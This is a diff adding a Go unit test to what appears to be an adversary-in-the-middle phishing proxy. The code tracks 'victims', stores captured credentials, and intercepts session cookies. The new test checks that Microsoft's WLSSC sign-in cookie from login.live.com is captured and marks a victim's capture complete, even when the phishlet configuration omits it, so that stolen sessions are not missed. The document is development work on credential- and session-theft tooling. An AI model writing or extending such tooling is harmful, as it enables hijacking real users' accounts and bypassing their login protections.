@@ -1,6 +1,7 @@
 package proxy
 
 import (
+	"context"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
@@ -195,5 +196,40 @@ func TestGetVictimsNeedsCompletion(t *testing.T) {
 	got := ds.GetVictims()
 	if len(got) != 1 || !got[0].Complete || got[0].Username != "a@b.test" {
 		t.Fatalf("completed capture not listed: %+v", got)
+	}
+}
+
+// A completion cookie that is not in the phishlet's auth_tokens list must
+// still be recorded and mark the capture complete. Microsoft's personal
+// sign-in sets WLSSC on login.live.com; if auth_tokens omits it the capture
+// would otherwise sit forever as "incomplete" and never alert.
+func TestCompletionCookieOutsideAuthTokens(t *testing.T) {
+	e, store := newCaptureEngine(t, `{"name":"t","phish_domain":"t.local",`+baseHosts+`}`)
+	store.UpsertSession("v1", "login.live.com", "fpc", "x", "1.2.3.4", "t", time.Time{})
+	store.UpsertCredential("v1", "a@b.test", "pw", nil, "1.2.3.4", "ua", "/", "t")
+
+	req := &http.Request{URL: mustURL(t, "/ppsecure/post.srf"), Host: "login.live.com"}
+	req = req.WithContext(context.WithValue(req.Context(), victimCtxKey, "v1"))
+	res := &http.Response{
+		Request: req,
+		Header:  http.Header{},
+	}
+	res.Header.Add("Set-Cookie", "WLSSC=TOK; Path=/; Domain=login.live.com")
+
+	if err := e.modifyResponse(res); err != nil {
+		t.Fatalf("modifyResponse: %v", err)
+	}
+	v := store.victimByID("v1")
+	if v == nil || !v.Complete {
+		t.Fatalf("capture not marked complete by a completion cookie outside auth_tokens: %+v", v)
+	}
+	found := false
+	for _, tok := range v.Tokens {
+		if tok.Name == "WLSSC" {
+			found = true
+		}
+	}
+	if !found {
+		t.Fatalf("completion cookie not stored: %v", v.Tokens)
 	}
 }
